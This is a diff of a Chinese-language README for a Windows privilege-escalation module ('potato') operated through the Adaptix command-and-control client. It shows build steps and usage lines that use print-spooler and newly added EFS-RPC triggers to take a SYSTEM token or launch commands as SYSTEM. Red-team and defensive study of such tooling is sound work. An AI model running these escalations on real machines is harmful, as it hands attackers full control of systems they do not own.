@@ -43,6 +43,8 @@ sudo apt install g++-mingw-w64-x86-64-posix gcc-mingw-w64-x86-64-posix
 # 2) 目标机上的用法（通过 Adaptix 客户端）
 potato token                      # spooler 触发 -> 直接把 SYSTEM 令牌塞进当前会话
 potato run C:\Windows\System32\cmd.exe /c whoami   # spooler 触发 -> 以 SYSTEM 起进程
+potato efs                         # EFS-RPC 触发（EfsPotato 路线）-> 直接把 SYSTEM 令牌塞进会话
+potato efs cmd.exe /c whoami       # EFS-RPC 触发 -> 以 SYSTEM 起进程
 ```
 
 ## 与 Adaptix beacon 的接口约定（逐条对齐本项目实现）
